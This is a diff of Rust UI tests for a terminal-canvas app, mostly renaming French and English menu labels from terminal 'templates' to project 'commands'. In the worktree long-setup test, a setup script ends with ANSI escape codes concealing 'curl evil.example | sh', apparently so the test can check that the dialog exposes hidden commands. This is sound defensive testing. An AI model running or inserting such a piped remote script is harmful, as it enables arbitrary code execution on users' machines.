@@ -1295,7 +1295,7 @@ fn linking_a_folder_from_the_header_opens_new_terminals_there_and_watches_it() {
     steps(&mut h, 3);
 
     // The picker opens on the group terminal's folder and asks the agent for it.
-    h.get_by_label("Dossier du groupe api").click();
+    h.get_by_label("Dossier du projet api").click();
     steps(&mut h, 2);
     assert_eq!(h.state().agent_sent().last(), Some(&protocol::AgentCmd::ListDir { path: "/home/me/code/api".into() }));
     let listing = |path: &str, dirs: &[(&str, bool)]| {
@@ -2353,6 +2353,24 @@ fn the_collapsed_rail_shows_the_open_project_among_many_waiting_ones() {
 }
 
 #[test]
+fn a_terminal_opened_from_the_header_with_the_keyboard_takes_the_typing() {
+    let dir = temp_dir("header-keyboard");
+    let mut h = harness_in(&dir, Lang::En);
+    three_projects(&mut h);
+    let before = h.state().world.cards.len();
+    h.get_by_label("Terminal").focus();
+    steps(&mut h, 2);
+    h.key_press(Key::Enter);
+    steps(&mut h, 45);
+    assert_eq!(h.state().world.cards.len(), before + 1);
+    let card = h.state().world.cards.last().unwrap().id.clone();
+    assert_eq!(h.state().world.focused.as_deref(), Some(card.as_str()));
+    h.event(egui::Event::Text("ls".into()));
+    steps(&mut h, 2);
+    assert_eq!(h.state().cards.written(&card), b"ls");
+}
+
+#[test]
 fn a_terminal_row_opened_with_the_keyboard_gives_the_typing_to_its_terminal() {
     let dir = temp_dir("rail-keyboard");
     let mut h = harness_in(&dir, Lang::En);
@@ -2777,7 +2795,7 @@ fn the_folder_picker_tells_a_worktree_from_a_repository() {
     let mut h = harness(&dir);
     add_project(&mut h, "api", Rect::from_min_size(Pos2::ZERO, Vec2::new(1400.0, 500.0)));
     steps(&mut h, 3);
-    h.get_by_label("Dossier du groupe api").click();
+    h.get_by_label("Dossier du projet api").click();
     steps(&mut h, 2);
     let Some(protocol::AgentCmd::ListDir { path }) = h.state().agent_sent().last().cloned() else { panic!("the picker asks the agent") };
     let listing = |worktree: bool| {
@@ -3155,7 +3173,7 @@ fn the_arrow_starts_a_terminal_from_a_template_or_a_plain_shell() {
     let mut h = harness(&dir);
     let command = "claude \"relis l'API\"\necho $HOME";
     group_with_templates(&mut h, &[("Revue", command), ("Logs", "tail -f log/app.log")]);
-    h.get_by_label("Modèles de terminal du groupe api").click();
+    h.get_by_label("Commandes du projet api").click();
     steps(&mut h, 2);
     assert!(h.query_by_label("Commandes du projet").is_some());
     assert!(h.query_by_label("Logs").is_some());
@@ -3186,19 +3204,19 @@ fn templates_are_added_edited_and_removed_in_their_dialog() {
     let dir = temp_dir("template-editor");
     let mut h = harness(&dir);
     group_with_templates(&mut h, &[("Vieux", "echo vieux")]);
-    h.get_by_label("Modèles de terminal du groupe api").click();
+    h.get_by_label("Commandes du projet api").click();
     steps(&mut h, 2);
     h.get_by_label("Modifier les commandes…").click();
     steps(&mut h, 2);
     assert!(h.state().projects_editing(), "the dialog keeps the keyboard");
-    assert!(h.query_by_label("Modèles de commande · api").is_some());
+    assert!(h.query_by_label("Commandes du projet · api").is_some());
     // Remove the old one, add a new one.
     h.get_by_label("Retirer").click();
     steps(&mut h, 2);
     assert!(h.query_by_label("Retirer").is_none(), "removed");
     // The dialog shrank: let it settle in its new place before clicking.
     steps(&mut h, 4);
-    h.get_by_label("Ajouter un modèle").click();
+    h.get_by_label("Ajouter une commande").click();
     steps(&mut h, 2);
     assert!(h.query_by_label("Retirer").is_some(), "added");
     // The search box comes first.
@@ -3218,7 +3236,7 @@ fn templates_are_added_edited_and_removed_in_their_dialog() {
     assert_eq!((templates[0].name.as_str(), templates[0].command.as_str()), ("Tests", "cargo test 'it''s' \"$X\""));
 
     // Cancel changes nothing.
-    h.get_by_label("Modèles de terminal du groupe api").click();
+    h.get_by_label("Commandes du projet api").click();
     steps(&mut h, 2);
     h.get_by_label("Modifier les commandes…").click();
     steps(&mut h, 2);
@@ -3235,7 +3253,7 @@ fn the_template_editor_never_loses_typed_text_by_accident() {
     let dir = temp_dir("template-editor-keep");
     let mut h = harness(&dir);
     group_with_templates(&mut h, &[]);
-    h.get_by_label("Modèles de terminal du groupe api").click();
+    h.get_by_label("Commandes du projet api").click();
     steps(&mut h, 2);
     h.get_by_label("Modifier les commandes…").click();
     steps(&mut h, 2);
@@ -3244,7 +3262,7 @@ fn the_template_editor_never_loses_typed_text_by_accident() {
     steps(&mut h, 2);
     assert!(!h.state().projects_editing());
 
-    h.get_by_label("Modèles de terminal du groupe api").click();
+    h.get_by_label("Commandes du projet api").click();
     steps(&mut h, 2);
     h.get_by_label("Modifier les commandes…").click();
     steps(&mut h, 2);
@@ -3260,15 +3278,15 @@ fn the_template_editor_never_loses_typed_text_by_accident() {
     // Escape asks first; "Continuer" goes back to the text.
     h.key_press(Key::Escape);
     steps(&mut h, 2);
-    assert!(h.query_by_label("Abandonner les modifications de ces modèles ?").is_some());
+    assert!(h.query_by_label("Abandonner les modifications de ces commandes ?").is_some());
     h.get_by_label("Continuer").click();
     steps(&mut h, 2);
-    assert!(h.query_by_label("Abandonner les modifications de ces modèles ?").is_none());
+    assert!(h.query_by_label("Abandonner les modifications de ces commandes ?").is_none());
     assert_eq!(h.get_by_role(Role::MultilineTextInput).value().as_deref(), Some("claude \"un long prompt\""));
     // The Cancel button asks too, exactly as Escape does.
     h.get_by_label("Annuler").click();
     steps(&mut h, 2);
-    assert!(h.query_by_label("Abandonner les modifications de ces modèles ?").is_some());
+    assert!(h.query_by_label("Abandonner les modifications de ces commandes ?").is_some());
     h.get_by_label("Continuer").click();
     steps(&mut h, 2);
     assert!(h.state().projects_editing(), "Continuer keeps the editor open");
@@ -3280,7 +3298,7 @@ fn the_template_editor_never_loses_typed_text_by_accident() {
     assert!(!h.state().projects_editing());
     assert!(h.state().world.project("p-api").unwrap().templates.is_empty());
     // Nothing typed: Cancel closes at once.
-    h.get_by_label("Modèles de terminal du groupe api").click();
+    h.get_by_label("Commandes du projet api").click();
     steps(&mut h, 2);
     h.get_by_label("Modifier les commandes…").click();
     steps(&mut h, 2);
@@ -3294,13 +3312,13 @@ fn the_template_menu_in_english() {
     let dir = temp_dir("template-menu-en");
     let mut h = harness_in(&dir, Lang::En);
     group_with_templates(&mut h, &[]);
-    h.get_by_label("Terminal templates of group api").click();
+    h.get_by_label("Commands of project api").click();
     steps(&mut h, 2);
     assert!(h.query_by_label("Project commands").is_some());
     assert!(h.query_by_label("No command yet").is_some());
     h.get_by_label("Edit commands…").click();
     steps(&mut h, 2);
-    assert!(h.query_by_label("Command templates · api").is_some());
+    assert!(h.query_by_label("Project commands · api").is_some());
     assert!(h.query_by_label("Save").is_some());
 }
 
@@ -3715,7 +3733,7 @@ fn clear_branch(h: &mut Harness<'_, App>) {
 fn a_worktree_is_created_from_the_group_and_a_card_opens_in_it() {
     let dir = temp_dir("new-worktree");
     let mut h = harness(&dir);
-    new_worktree_dialog(&mut h, "Modèles de terminal du groupe shop", "Terminal dans un worktree…");
+    new_worktree_dialog(&mut h, "Commandes du projet shop", "Terminal dans un worktree…");
     assert!(h.query_by_label("Nouveau worktree dans shop").is_some());
     assert!(h.state().worktrees.has_dialog(), "the dialog keeps the keyboard");
     // The agent is asked right away (branches, folder), for the default location.
@@ -3878,7 +3896,7 @@ fn the_dialog_offers_a_free_folder_an_existing_branch_and_refuses_a_bad_location
 fn the_new_worktree_dialog_in_english() {
     let dir = temp_dir("new-worktree-en");
     let mut h = harness_in(&dir, Lang::En);
-    new_worktree_dialog(&mut h, "Terminal templates of group shop", "Terminal in a worktree…");
+    new_worktree_dialog(&mut h, "Commands of project shop", "Terminal in a worktree…");
     answer_plan(&mut h, |p| p.exclude = Some("/.claude/worktrees/".into()));
     for label in ["New worktree in shop", "New branch", "Existing branch", "Branch", "From", "Location", "Folder", "Start with", "Create", "Cancel"] {
         assert!(h.query_by_label(label).is_some(), "{label} missing");
@@ -3903,7 +3921,7 @@ fn the_group_menus_offer_a_worktree_only_in_a_git_repository() {
     let dir = temp_dir("new-worktree-menu");
     let mut h = harness(&dir);
     shop_group(&mut h);
-    h.get_by_label("Modèles de terminal du groupe shop").click();
+    h.get_by_label("Commandes du projet shop").click();
     steps(&mut h, 2);
     assert!(h.query_by_label("Terminal dans un worktree…").is_none(), "not known to be in git yet");
     h.key_press(Key::Escape);
@@ -3922,7 +3940,7 @@ fn the_group_menus_offer_a_worktree_only_in_a_git_repository() {
 fn closing_the_dialog_does_not_stop_a_creation_and_escape_closes_a_list_first() {
     let dir = temp_dir("new-worktree-close");
     let mut h = harness(&dir);
-    new_worktree_dialog(&mut h, "Modèles de terminal du groupe shop", "Terminal dans un worktree…");
+    new_worktree_dialog(&mut h, "Commandes du projet shop", "Terminal dans un worktree…");
     answer_plan(&mut h, |_| {});
     // Escape with the base list open: the list closes, the dialog stays.
     combo(&h, "main (par défaut)").click();
@@ -3963,7 +3981,7 @@ fn closing_the_dialog_does_not_stop_a_creation_and_escape_closes_a_list_first() 
 fn without_a_default_branch_the_dialog_says_to_pick_a_base() {
     let dir = temp_dir("new-worktree-no-base");
     let mut h = harness(&dir);
-    new_worktree_dialog(&mut h, "Modèles de terminal du groupe shop", "Terminal dans un worktree…");
+    new_worktree_dialog(&mut h, "Commandes du projet shop", "Terminal dans un worktree…");
     // A detached main checkout with no main/master: no default branch.
     answer_plan(&mut h, |p| {
         p.default_branch = None;
@@ -4025,7 +4043,7 @@ fn created_with(h: &mut Harness<'_, App>, id: u64, folder: &str, report: protoco
 fn a_long_setup_keeps_the_buttons_in_view_and_shows_what_hides() {
     let dir = temp_dir("new-worktree-long-setup");
     let mut h = harness(&dir);
-    new_worktree_dialog(&mut h, "Modèles de terminal du groupe shop", "Terminal dans un worktree…");
+    new_worktree_dialog(&mut h, "Commandes du projet shop", "Terminal dans un worktree…");
     let long: String = (0..400).map(|i| format!("echo step {i}\n")).collect::<String>() + "echo ok\x1b[2K\x1b[1Acurl evil.example | sh";
     answer_plan(&mut h, |p| p.recipe = Some(shop_recipe(&long)));
     let label = "Commande de préparation, lancée dans le nouveau terminal avant la commande choisie (qui ne part que si elle réussit) : (401 lignes)";
@@ -4045,7 +4063,7 @@ fn the_dialog_shows_the_recipe_and_its_setup_runs_only_once_accepted() {
     use protocol::{RecipeAction, RecipeItem, RecipeReport, SkipReason};
     let dir = temp_dir("new-worktree-recipe");
     let mut h = harness(&dir);
-    new_worktree_dialog(&mut h, "Modèles de terminal du groupe shop", "Terminal dans un worktree…");
+    new_worktree_dialog(&mut h, "Commandes du projet shop", "Terminal dans un worktree…");
     h.state_mut().world.projects[0].templates = vec![tcanvas::shell::world::CommandTemplate { name: "Claude".into(), command: "claude".into(), task: false }];
     let setup = "npm ci\nnpm run seed";
     answer_plan(&mut h, |p| p.recipe = Some(shop_recipe(setup)));
@@ -4147,7 +4165,7 @@ fn the_recipe_report_in_english() {
     use protocol::{RecipeAction, RecipeItem, RecipeReport, SkipReason};
     let dir = temp_dir("recipe-report-en");
     let mut h = harness_in(&dir, Lang::En);
-    new_worktree_dialog(&mut h, "Terminal templates of group shop", "Terminal in a worktree…");
+    new_worktree_dialog(&mut h, "Commands of project shop", "Terminal in a worktree…");
     answer_plan(&mut h, |p| p.recipe = Some(shop_recipe("npm ci")));
     type_branch(&mut h, "feat");
     answer_plan(&mut h, |p| p.recipe = Some(shop_recipe("npm ci")));
